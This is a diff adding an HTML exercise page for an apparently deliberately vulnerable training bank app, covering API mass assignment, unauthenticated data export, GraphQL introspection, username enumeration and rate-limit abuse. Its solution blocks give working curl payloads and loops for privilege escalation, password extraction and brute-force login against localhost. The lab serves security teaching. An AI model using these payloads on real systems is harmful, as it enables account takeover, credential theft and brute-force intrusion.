@@ -1,0 +1,365 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Lab 6: API Security & Mass Assignment - FakeBank</title>
+    <link rel="stylesheet" href="/styles.css">
+    <style>
+        .lab-header {
+            background: linear-gradient(135deg, #6366f1, #4338ca);
+            color: #fff;
+            padding: 2rem 0;
+        }
+
+        .exercise {
+            background: #fff;
+            border-radius: 10px;
+            padding: 2rem;
+            margin: 1.5rem 0;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, .08);
+            border-left: 4px solid #6366f1;
+        }
+
+        .exercise h3 {
+            color: #4338ca;
+            margin-bottom: .5rem;
+        }
+
+        .exercise .objective {
+            background: #eef2ff;
+            padding: 1rem;
+            border-radius: 6px;
+            margin: 1rem 0;
+        }
+
+        .exercise .hint {
+            background: #fffbeb;
+            padding: 1rem;
+            border-radius: 6px;
+            margin: 1rem 0;
+            border-left: 3px solid #f59e0b;
+            display: none;
+        }
+
+        .exercise .solution {
+            background: #f0fdf4;
+            padding: 1rem;
+            border-radius: 6px;
+            margin: 1rem 0;
+            border-left: 3px solid #22c55e;
+            display: none;
+        }
+
+        .toggle-btn {
+            padding: .4rem .8rem;
+            font-size: .85rem;
+            cursor: pointer;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            background: #f9fafb;
+            margin-right: .5rem;
+        }
+
+        code {
+            background: #1f2937;
+            color: #10b981;
+            padding: .2rem .5rem;
+            border-radius: 4px;
+            font-size: .85rem;
+        }
+
+        pre {
+            background: #1f2937;
+            color: #10b981;
+            padding: 1rem;
+            border-radius: 6px;
+            overflow-x: auto;
+            margin: 1rem 0;
+        }
+
+        .owasp-ref {
+            display: inline-block;
+            background: #fee2e2;
+            color: #dc2626;
+            padding: .2rem .6rem;
+            border-radius: 12px;
+            font-size: .75rem;
+            font-weight: 600;
+            margin-bottom: .5rem;
+        }
+
+        .nav-lab {
+            display: flex;
+            justify-content: space-between;
+            margin: 2rem 0;
+        }
+
+        .nav-lab a {
+            padding: .6rem 1.2rem;
+            background: #2563eb;
+            color: #fff;
+            text-decoration: none;
+            border-radius: 6px;
+        }
+
+        .concept-box {
+            background: #eef2ff;
+            border-left: 4px solid #6366f1;
+            padding: 1.5rem;
+            border-radius: 0 8px 8px 0;
+            margin: 1.5rem 0;
+        }
+
+        .concept-box h3 {
+            color: #4338ca;
+            margin-bottom: .5rem;
+        }
+    </style>
+</head>
+
+<body>
+    <header>
+        <nav class="navbar">
+            <div class="container">
+                <div class="logo">
+                    <h1>🏦 FakeBank Lab</h1>
+                </div>
+                <ul class="nav-links">
+                    <li><a href="/lab">← Dashboard</a></li>
+                    <li><a href="/lab/logic">Logic</a></li>
+                    <li><a href="/lab/xss">XSS</a></li>
+                    <li><a href="/lab/api" class="active">API</a></li>
+                    <li><a href="/lab/ssrf">SSRF</a></li>
+                    <li><a href="/lab/crypto">Crypto</a></li>
+                </ul>
+            </div>
+        </nav>
+    </header>
+
+    <section class="lab-header">
+        <div class="container">
+            <span class="owasp-ref">OWASP A01:2021 — Broken Access Control</span>
+            <h1>🔌 Lab 6: API Security & Mass Assignment</h1>
+            <p>Exploit API design flaws, mass assignment, GraphQL abuse, and data export vulnerabilities.</p>
+        </div>
+    </section>
+
+    <main>
+        <div class="container">
+
+            <div class="concept-box">
+                <h3>📡 API Security Fundamentals</h3>
+                <p><strong>Mass Assignment</strong> happens when an API blindly accepts all fields from user input
+                    without whitelisting. An attacker can set fields they shouldn't control — like <code>role</code>,
+                    <code>balance</code>, or <code>isAdmin</code>.</p>
+                <p><strong>BOLA (Broken Object-Level Authorization)</strong> is when API endpoints don't verify the
+                    requesting user owns the resource. It's the #1 API vulnerability (OWASP API Top 10).</p>
+            </div>
+
+            <div class="exercise">
+                <h3>Exercise 6.1: Mass Assignment on Registration</h3>
+                <span class="owasp-ref">OWASP API6:2023 — Mass Assignment</span>
+                <div class="objective"><strong>🎯 Objective:</strong> Register a new account and assign yourself admin
+                    privileges and a massive balance by injecting extra fields.</div>
+                <ol>
+                    <li>Register normally: <code>{"username":"newuser","password":"pass123"}</code></li>
+                    <li>Notice the response — you get <code>role: "user"</code> and <code>balance: 1000</code></li>
+                    <li>Now register with extra fields:
+                        <code>{"username":"hacker","password":"pass","role":"admin","balance":999999}</code></li>
+                    <li>Verify with: <code>GET /api/v1/users/</code> (find your user ID)</li>
+                </ol>
+                <button class="toggle-btn" onclick="toggle(this,'hint1')">💡 Show Hint</button>
+                <button class="toggle-btn" onclick="toggle(this,'sol1')">✅ Show Solution</button>
+                <div id="hint1" class="hint">
+                    <strong>Hint:</strong> The API uses <code>...req.body</code> (spread operator) to copy ALL submitted
+                    fields into the user object. There's no whitelist.
+                </div>
+                <div id="sol1" class="solution">
+                    <pre># Normal registration
+curl -X POST http://localhost:3000/api/v1/register \
+  -H "Content-Type: application/json" \
+  -d '{"username":"normal_user","password":"password123"}'
+# Response: role:"user", balance:1000
+
+# Mass Assignment Attack — inject role and balance
+curl -X POST http://localhost:3000/api/v1/register \
+  -H "Content-Type: application/json" \
+  -d '{"username":"hacker_admin","password":"pass","role":"admin","balance":999999}'
+# Response: role:"admin", balance:999999 ← CRITICAL!
+
+# Verify
+curl http://localhost:3000/api/v1/export/users
+# Your new admin account is in the list</pre>
+                    <p><strong>Fix:</strong> Whitelist allowed fields:
+                        <code>const { username, password } = req.body;</code></p>
+                </div>
+            </div>
+
+            <div class="exercise">
+                <h3>Exercise 6.2: Mass Assignment on Profile Update</h3>
+                <span class="owasp-ref">OWASP API6:2023</span>
+                <div class="objective"><strong>🎯 Objective:</strong> Update your profile to escalate privileges by
+                    injecting <code>role</code> and <code>balance</code> fields.</div>
+                <ol>
+                    <li>Update profile normally: <code>PUT /api/v1/users/4/profile</code> with
+                        <code>{"bio":"Student"}</code></li>
+                    <li>Now try: <code>{"bio":"Student","role":"admin","balance":500000}</code></li>
+                    <li>Verify: <code>GET /api/v1/users/4</code></li>
+                </ol>
+                <button class="toggle-btn" onclick="toggle(this,'sol2')">✅ Show Solution</button>
+                <div id="sol2" class="solution">
+                    <pre># Legitimate profile update
+curl -X PUT http://localhost:3000/api/v1/users/4/profile \
+  -H "Content-Type: application/json" \
+  -d '{"bio":"Just a normal student"}'
+
+# Mass assignment — escalate privileges
+curl -X PUT http://localhost:3000/api/v1/users/4/profile \
+  -H "Content-Type: application/json" \
+  -d '{"bio":"Innocent bio","role":"admin","balance":500000}'
+
+# Verify
+curl http://localhost:3000/api/v1/users/4
+# role: "admin", balance: 500000</pre>
+                </div>
+            </div>
+
+            <div class="exercise">
+                <h3>Exercise 6.3: Unauthenticated Data Export</h3>
+                <span class="owasp-ref">OWASP API1:2023 — BOLA</span>
+                <div class="objective"><strong>🎯 Objective:</strong> Access the full user database export without any
+                    authentication.</div>
+                <ol>
+                    <li>Try: <code>GET /api/v1/export/users</code></li>
+                    <li>No token, no login, no auth — does it give you everything?</li>
+                    <li>What sensitive data is exposed? (passwords, balances, roles)</li>
+                </ol>
+                <button class="toggle-btn" onclick="toggle(this,'sol3')">✅ Show Solution</button>
+                <div id="sol3" class="solution">
+                    <pre># No authentication needed!
+curl http://localhost:3000/api/v1/export/users | python3 -m json.tool
+# Returns ALL users with:
+# - usernames
+# - passwords (in plaintext!)
+# - account balances
+# - roles
+# - email addresses</pre>
+                    <p><strong>Impact:</strong> Full database breach. All credentials, financial data, and PII exposed.
+                        CVSS: 9.1 CRITICAL</p>
+                </div>
+            </div>
+
+            <div class="exercise">
+                <h3>Exercise 6.4: GraphQL-like Introspection & Abuse</h3>
+                <span class="owasp-ref">OWASP API8:2023 — Security Misconfiguration</span>
+                <div class="objective"><strong>🎯 Objective:</strong> Abuse the GraphQL-like endpoint to extract data
+                    using introspection and injection.</div>
+                <ol>
+                    <li>Query users: <code>{"query":"{ users { id username } }"}</code></li>
+                    <li>Try introspection: <code>{"query":"{ __schema { types } }"}</code></li>
+                    <li>Try accessing sensitive fields:
+                        <code>{"query":"{ users { id username password role balance } }"}</code></li>
+                </ol>
+                <button class="toggle-btn" onclick="toggle(this,'hint4')">💡 Show Hint</button>
+                <button class="toggle-btn" onclick="toggle(this,'sol4')">✅ Show Solution</button>
+                <div id="hint4" class="hint">
+                    <strong>Hint:</strong> The endpoint at <code>POST /api/v1/graphql</code> simulates GraphQL. Try the
+                    standard introspection query <code>__schema</code> or request different entity types.
+                </div>
+                <div id="sol4" class="solution">
+                    <pre># Query all users
+curl -X POST http://localhost:3000/api/v1/graphql \
+  -H "Content-Type: application/json" \
+  -d '{"query":"{ users { id username } }"}'
+
+# Introspection — reveal schema
+curl -X POST http://localhost:3000/api/v1/graphql \
+  -H "Content-Type: application/json" \
+  -d '{"query":"{ __schema { types } }"}'
+# Returns: available types (User, Message, Transaction)
+
+# Query users with password field exposed
+curl -X POST http://localhost:3000/api/v1/graphql \
+  -H "Content-Type: application/json" \
+  -d '{"query":"{ users { id username password balance role } }"}'</pre>
+                </div>
+            </div>
+
+            <div class="exercise">
+                <h3>Exercise 6.5: Username Enumeration via API</h3>
+                <span class="owasp-ref">OWASP API3:2023 — Broken Object Property Level Auth</span>
+                <div class="objective"><strong>🎯 Objective:</strong> Use the username check endpoint to enumerate valid
+                    usernames for a brute-force attack.</div>
+                <ol>
+                    <li>Check: <code>GET /api/v1/check-username/admin</code></li>
+                    <li>Check: <code>GET /api/v1/check-username/nonexistent_user</code></li>
+                    <li>Compare the responses — can you tell which users exist?</li>
+                    <li>Write a loop to check: admin, john_doe, jane_smith, test, root, bob_manager, alice_support</li>
+                </ol>
+                <button class="toggle-btn" onclick="toggle(this,'sol5')">✅ Show Solution</button>
+                <div id="sol5" class="solution">
+                    <pre># Check individual usernames
+curl http://localhost:3000/api/v1/check-username/admin
+# {"available":false} ← user EXISTS
+
+curl http://localhost:3000/api/v1/check-username/randomuser123
+# {"available":true} ← user doesn't exist
+
+# Enumerate valid users with a loop
+for user in admin john_doe jane_smith test bob_manager alice_support root; do
+  echo -n "$user: "
+  curl -s "http://localhost:3000/api/v1/check-username/$user" | python3 -c "import sys,json; d=json.load(sys.stdin); print('EXISTS' if not d['available'] else 'not found')"
+done</pre>
+                    <p><strong>Lesson:</strong> This endpoint should rate-limit and return generic responses, or use a
+                        CAPTCHA.</p>
+                </div>
+            </div>
+
+            <div class="exercise">
+                <h3>Exercise 6.6: No Rate Limiting on API Endpoints</h3>
+                <span class="owasp-ref">OWASP API4:2023 — Unrestricted Resource Consumption</span>
+                <div class="objective"><strong>🎯 Objective:</strong> Demonstrate that the API has no rate limiting,
+                    enabling brute-force and DoS attacks.</div>
+                <ol>
+                    <li>Send 50 rapid login attempts with wrong passwords</li>
+                    <li>Send 50 rapid requests to the search endpoint</li>
+                    <li>Are you ever blocked, throttled, or rate-limited?</li>
+                </ol>
+                <button class="toggle-btn" onclick="toggle(this,'sol6')">✅ Show Solution</button>
+                <div id="sol6" class="solution">
+                    <pre># Brute-force login — no rate limiting
+for i in $(seq 1 50); do
+  curl -s -X POST http://localhost:3000/api/v1/login \
+    -H "Content-Type: application/json" \
+    -d "{\"username\":\"admin\",\"password\":\"guess$i\"}" | head -c 60
+  echo " (attempt $i)"
+done
+# All 50 attempts go through instantly — no lockout!
+
+# API abuse — rapid data extraction
+for i in $(seq 1 7); do
+  curl -s "http://localhost:3000/api/v1/users/$i" | head -c 80
+  echo ""
+done
+# All data returned without any throttling</pre>
+                </div>
+            </div>
+
+            <div class="nav-lab">
+                <a href="/lab/xss">← Lab 5: XSS</a>
+                <a href="/lab/ssrf">Next: SSRF →</a>
+            </div>
+        </div>
+    </main>
+
+    <footer>
+        <div class="container">
+            <p>&copy; 2026 FakeBank Lab. Educational purposes only.</p>
+        </div>
+    </footer>
+    <script>function toggle(btn, id) { const el = document.getElementById(id); el.style.display = el.style.display === 'none' || !el.style.display ? 'block' : 'none'; }</script>
+</body>
+
+</html>
